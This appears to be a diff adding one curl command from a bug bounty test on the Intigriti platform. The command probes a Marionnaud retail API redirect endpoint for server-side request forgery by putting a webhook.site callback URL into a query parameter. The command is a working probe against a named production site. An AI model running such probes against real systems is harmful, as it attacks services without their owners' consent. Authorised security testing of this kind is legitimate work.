@@ -1,0 +1,6 @@
+curl -sS -D headers.txt -o body.bin -w '%{http_code}' -X GET
+  -H
+  User-Agent:\ Mozilla/5.0\ \(compatible\;\ intigriti-0xtefasoliman\)
+  -H
+  X-intigriti-Username:\ 0xtefasoliman
+  https://api.marionnaud.fr/api/v2/mfr/redirects/commun/boutique/venteenligne/marques/detail.asp\?langue=1\&itemmod=home\&itemmodordre=1\&pays=1\&nextitemmodordre=https://webhook.site/c91df16c-3eb3-4cfe-9e6e-dc4bce5bd485/ssrf-marionnaud\&marqueid=226\&lang=fr_FR\&curr=EUR
